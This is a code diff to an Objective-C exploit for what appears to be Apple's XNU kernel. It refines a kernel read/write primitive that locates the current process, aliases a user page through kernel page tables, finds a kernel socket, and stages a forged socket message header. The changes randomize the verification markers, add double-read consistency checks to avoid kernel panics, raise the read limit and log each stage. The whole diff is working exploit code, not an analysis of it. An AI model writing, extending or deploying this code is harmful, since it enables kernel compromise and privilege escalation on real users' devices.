@@ -6,6 +6,7 @@
 #import <sys/mman.h>
 #import <sys/socket.h>
 #import <syslog.h>
+#import <stdlib.h>
 #import <unistd.h>
 
 static const uint64_t kSocketPageSize = 0x4000ULL;
@@ -139,6 +140,8 @@ typedef struct {
     uint64_t savedQueue[KRWSocketQueueWordCount];
     uint64_t scratchAddress;
     uint64_t scratchBaseline;
+    uint64_t marker;
+    uint64_t markerB;
     BOOL scratchNeedsRestore;
     unsigned changedQueueMask;
 } KRWSocketSetup;
@@ -253,7 +256,14 @@ static BOOL socket_open_resources(KRWSocketSetup* setup, KRWSocketFail fail) {
     }
     setup->pageLocked = YES;
     memset(setup->page, 0, kSocketPageSize);
-    *(uint64_t*)((uint8_t*)setup->page + kSocketMarkerOffset) = kSocketOriginalMarker;
+    uint64_t m0 = ((uint64_t)arc4random() << 32) | (uint64_t)arc4random();
+    uint64_t m1 = ((uint64_t)arc4random() << 32) | (uint64_t)arc4random();
+    if (!m0 || m0 == kSocketOriginalMarker) m0 = 0x52A1D3C4B5E697ULL;
+    if (!m1 || m1 == m0) m1 = m0 ^ 0x9E3779B97F4A7C15ULL;
+    setup->marker = m0;
+    setup->markerB = m1;
+    *(uint64_t*)((uint8_t*)setup->page + kSocketMarkerOffset) = m0;
+    *(uint64_t*)((uint8_t*)setup->page + kSocketMarkerOffset + 8) = m1;
     return YES;
 }
 
@@ -335,10 +345,11 @@ static BOOL socket_map_user_page(const KRWKernelLayout* layout, uint64_t slide, 
     }
 
     if (!socket_map_physical_page(layout, slide, &aperture, leaf & tableMask, pageAlias, readWord, readPointer, fail)) return NO;
-    uint64_t observed = 0;
+    uint64_t observed = 0, observedB = 0;
     syslog(LOG_ALERT, "KRWDBG mapped rootVA=0x%llx rootPA=0x%llx leaf=0x%llx pageAlias=0x%llx", (unsigned long long)rootVA, (unsigned long long)rootPA, (unsigned long long)leaf, (unsigned long long)*pageAlias);
-    if (!readWord(*pageAlias + kSocketMarkerOffset, &observed, @"shared-page marker")) return NO;
-    return observed == kSocketOriginalMarker ? YES : fail(@"shared-page alias marker did not match");
+    if (!readWord(*pageAlias + kSocketMarkerOffset, &observed, @"shared-page marker") ||
+        !readWord(*pageAlias + kSocketMarkerOffset + 8, &observedB, @"shared-page markerB")) return NO;
+    return (observed == setup->marker && observedB == setup->markerB) ? YES : fail([NSString stringWithFormat:@"shared-page alias random marker mismatch got=%@/%@", krw_hex(observed), krw_hex(observedB)]);
 }
 
 static BOOL socket_find_kernel_socket(const KRWKernelLayout* layout, uint64_t slide, KRWSocketSetup* setup, KRWSocketReadWord readWord, KRWSocketReadPointer readPointer, KRWSocketFail fail) {
@@ -389,13 +400,13 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     uint64_t* marker = (uint64_t*)((uint8_t*)setup->page + kSocketMarkerOffset);
     uint64_t value = 0;
     const uint64_t markerAddress = setup->pageAlias + kSocketMarkerOffset;
-    if (socket_read_range(message, setup->fds[1], markerAddress, &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != kSocketOriginalMarker) {
+    if (socket_read_range(message, setup->fds[1], markerAddress, &value, sizeof(value), MSG_PEEK | MSG_DONTWAIT) != sizeof(value) || value != setup->marker) {
         return fail([NSString stringWithFormat:@"socket carrier read failed errno=%d value=%@", errno, krw_hex(value)]);
     }
     if (socket_write_range(message, setup->fds[0], markerAddress, &kSocketChangedMarker, sizeof(kSocketChangedMarker), 0) != sizeof(kSocketChangedMarker) || *marker != kSocketChangedMarker) {
         return fail(@"socket carrier did not write the app page");
     }
-    if (socket_write_range(message, setup->fds[0], markerAddress, &kSocketOriginalMarker, sizeof(kSocketOriginalMarker), 0) != sizeof(kSocketOriginalMarker) || *marker != kSocketOriginalMarker) {
+    if (socket_write_range(message, setup->fds[0], markerAddress, &setup->marker, sizeof(setup->marker), 0) != sizeof(setup->marker) || *marker != setup->marker) {
         return fail(@"socket carrier did not restore the app page");
     }
 
@@ -429,7 +440,7 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
     // Public writes require a steady eight-byte receive count.
     if (socket_write_range(message, setup->fds[0], setup->kernelSocket + kSocketReceiveQueueOffset, setup->savedQueue, 8, MSG_DONTWAIT) != 8) return fail(@"socket carrier count normalization failed");
     value = 0;
-    if (socket_read_range(message, setup->fds[1], markerAddress, &value, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || value != kSocketOriginalMarker) {
+    if (socket_read_range(message, setup->fds[1], markerAddress, &value, 8, MSG_PEEK | MSG_DONTWAIT) != 8 || value != setup->marker) {
         return fail(@"socket carrier normalization read failed");
     }
     return YES;
@@ -486,8 +497,9 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
       syslog(LOG_ALERT, "KRWDBG FAIL: %s", message.UTF8String);
       return NO;
     };
-    KRWSocketReadWord readWord = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
-      if (reads >= 256) return fail(@"socket carrier setup reached its 256-read limit");
+    __block KRWSocketReadWord rawReadWord = nil;
+    rawReadWord = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
+      if (reads >= 2048) return fail(@"socket carrier setup reached its 2048-read limit");
       // Exact mirror of XNU copy_validate_kernel_addr(kaddr, 8): refuse out-of-range
       // VAs cleanly before bulk host_statistics copyout can panic in copyio.c:410.
       uint64_t kaddrC = (address & (1ULL << 55)) ? (address | 0xffffff8000000000ULL) : (address & 0x7ffffffffffULL);
@@ -502,6 +514,23 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
           return fail([NSString stringWithFormat:@"%@ read failed: %@", label, self.errorMessage]);
       }
       ++reads;
+      return YES;
+    };
+    // Guard every setup word against stale host_statistics cache / bulk pointer lag:
+    // read once, read an unrelated 16-byte window far away, then read again and
+    // require identical values. Any inconsistency fails setup cleanly before any
+    // socket or ANE mutation can touch a wrong address.
+    uint64_t flushBase = 0xfffffff007be58c0ULL + self.slide;
+    KRWSocketReadWord readWord = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
+      uint64_t a = 0, b = 0, dummy = 0;
+      if (!rawReadWord(address, &a, label)) return NO;
+      uint64_t flushAddr = (address & ~0xfULL) == (flushBase & ~0xfULL) ? (flushBase + 0x40ULL) : flushBase;
+      if (!rawReadWord(flushAddr, &dummy, @"bulk cache flush read")) return NO;
+      if (!rawReadWord(address, &b, label)) return NO;
+      if (a != b) {
+          return fail([NSString stringWithFormat:@"%@ inconsistent bulk read %@ vs %@ at %@", label, krw_hex(a), krw_hex(b), krw_hex(address)]);
+      }
+      *value = a;
       return YES;
     };
     KRWSocketReadPointer readPointer = ^BOOL(uint64_t address, uint64_t* value, NSString* label) {
@@ -533,9 +562,36 @@ static BOOL socket_install_and_verify(KRWContext* context, KRWSocketSetup* setup
                 [self emit:[NSString stringWithFormat:@"KRW kernel_map bounds lo=%@ hi=%@", krw_hex(guardMapLo), krw_hex(guardMapHi)]];
             }
             if (!socket_open_resources(&setup, fail)) break;
+            [self emit:@"KRW socket stage: resources open"];
             if (!socket_find_self_process(&_layout, self.slide, setup.vaBits, readWord, &setup.selfProc, fail)) break;
+            [self emit:[NSString stringWithFormat:@"KRW socket stage: selfProc=%@", krw_hex(setup.selfProc)]];
             if (!socket_map_user_page(&_layout, self.slide, &setup, readWord, readPointer, &setup.pageAlias, fail)) break;
+            [self emit:[NSString stringWithFormat:@"KRW socket stage: user page alias=%@ verified", krw_hex(setup.pageAlias)]];
             if (!socket_find_kernel_socket(&_layout, self.slide, &setup, readWord, readPointer, fail)) break;
+            [self emit:[NSString stringWithFormat:@"KRW socket stage: kernelSocket=%@", krw_hex(setup.kernelSocket)]];
+
+            // Stage the exact message header locally and verify it through the
+            // kernel pageAlias mapping before any ANE write or send() call.
+            KRWSocketMessageHeader* staged = (KRWSocketMessageHeader*)((uint8_t*)setup.page + kSocketMessageOffset);
+            staged->type = 1;
+            staged->flags = 1;
+            staged->extentReference = setup.pageAlias + kSocketExtentReferenceOffset;
+            socket_set_range(staged, setup.kernelSocket + kSocketReceiveQueueOffset, sizeof(setup.savedQueue), 0);
+            __sync_synchronize();
+            uint64_t expQ[8];
+            memcpy(expQ, staged, sizeof(expQ));
+            BOOL stageOk = YES;
+            for (unsigned qi = 0; qi < 8; ++qi) {
+                uint64_t gotQ = 0;
+                if (!readWord(setup.pageAlias + kSocketMessageOffset + qi * 8, &gotQ, @"staged message alias verify")) { stageOk = NO; break; }
+                if (gotQ != expQ[qi]) {
+                    fail([NSString stringWithFormat:@"staged message qword %u mismatch via alias got=%@ want=%@", qi, krw_hex(gotQ), krw_hex(expQ[qi])]);
+                    stageOk = NO;
+                    break;
+                }
+            }
+            if (!stageOk) break;
+            [self emit:@"KRW socket stage: staged message verified through pageAlias"];
 
             if (![self endBulkReadSession]) {
                 fail([NSString stringWithFormat:@"socket setup read cleanup failed: %@", self.errorMessage]);
